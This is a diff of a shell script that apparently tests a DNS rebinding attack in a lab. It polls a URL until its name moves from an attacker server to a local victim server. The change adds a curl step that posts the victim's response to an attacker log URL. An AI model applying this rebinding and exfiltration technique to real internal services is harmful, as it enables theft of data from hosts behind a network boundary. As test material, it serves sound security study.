@@ -1,31 +1,32 @@
 #!/bin/sh
-# rebind <url>: ask for the same URL until its name moves from the attacker's
-# server, on 127.0.0.2, to the victim's, on 127.0.0.1. Needs python3.
+# rebind <url> <log url>: ask for the same URL until its name moves from the
+# attacker's server, on the gateway, to the victim's, on 127.0.0.1; then post
+# what the victim said to the log URL, as the attacker's page does in a
+# browser. Needs python3.
 i=0 # DHCP may still be running
 until ip -4 route | grep -q ^default || [ $i -ge 20 ]; do i=$((i + 1)); sleep 1; done
-serve() { # serve <address> <name>
-	mkdir -p "$2" && echo "$2" >"$2/index.html"
-	python3 -m http.server --bind "$1" --directory "$2" 8080 >/dev/null 2>&1 &
-	pids="$pids $!"
-}
-serve 127.0.0.2 attacker
-serve 127.0.0.1 victim
-trap 'kill $pids' EXIT
+mkdir -p victim && echo victim >victim/index.html
+python3 -m http.server --bind 127.0.0.1 --directory victim 8080 >/dev/null 2>&1 &
+trap "kill $!" EXIT
 # By address: a request by name would use up an answer.
-for ip in 127.0.0.2 127.0.0.1; do
-	i=0
-	until curl -s -o /dev/null -m 2 "http://$ip:8080/"; do
-		i=$((i + 1))
-		[ $i -lt 20 ] || { echo "no server on $ip"; exit 1; }
-		sleep 1
-	done
+i=0
+until curl -s -o /dev/null -m 2 http://127.0.0.1:8080/; do
+	i=$((i + 1))
+	[ $i -lt 20 ] || { echo "no server on 127.0.0.1"; exit 1; }
+	sleep 1
 done
 
 last= i=0
 while [ $i -lt 30 ]; do
-	now=$(curl -s -m 5 "$1")
+	now=$(curl -s -m 10 "$1")
+	case $now in *"<title>attacker</title>"*) now=attacker ;; esac
 	[ "$now" = "$last" ] || echo "after ${i}s: ${now:-no answer}"
-	[ "$last" = attacker ] && [ "$now" = victim ] && exit 0
+	if [ "$last" = attacker ] && [ "$now" = victim ]; then
+		status=$(curl -s -m 10 -o /dev/null -w '%{http_code}' --data "$now" "$2")
+		echo "sent to the attacker: $status"
+		[ "$status" = 204 ]
+		exit
+	fi
 	last=$now i=$((i + 1))
 	sleep 1
 done
